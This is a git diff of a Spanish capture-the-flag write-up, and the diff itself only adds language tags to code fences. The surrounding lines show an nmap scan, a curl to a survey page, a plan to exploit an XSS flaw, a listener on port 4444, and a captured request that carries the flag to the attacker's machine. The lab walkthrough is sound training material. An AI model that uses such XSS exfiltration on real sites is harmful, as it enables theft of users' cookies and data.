@@ -23,7 +23,7 @@ Lo más probable es que sea linux o mac.
 `http://vmip:5000`
 Sigo con nmap para saber qué puertos tiene abiertos.
 `nmap -sVC vmip`
-```
+```text
 PORT     STATE SERVICE VERSION
 22/tcp   open  ssh     OpenSSH 9.6p1 Ubuntu 3ubuntu13.14 (Ubuntu Linux; protocol 2.0)
 | ssh-hostkey: 
@@ -50,7 +50,7 @@ Sabiendo eso veo una oportunidad para explotar un XSS.
 
 Hago un `curl` a la parte de la página de las encuestas.
 `curl http://vmip:5000/survey`
-```
+```html
 <!DOCTYPE html>
 <html lang="en">
 <head>
@@ -192,7 +192,7 @@ Pongo el listener en el puerto `4444`.
 Me pongo a rellenar el formulario con todos los payloads que pueda y lo mando.
 ### Obtención de flag
 Y al mandarlo recibo una respuesta con la flag:
-```
+```text
 connect to [vmip] from (UNKNOWN) [atckip] 50368
 GET /?c=flag=THM{FLAG} HTTP/1.1
 Host: vmip:PORT
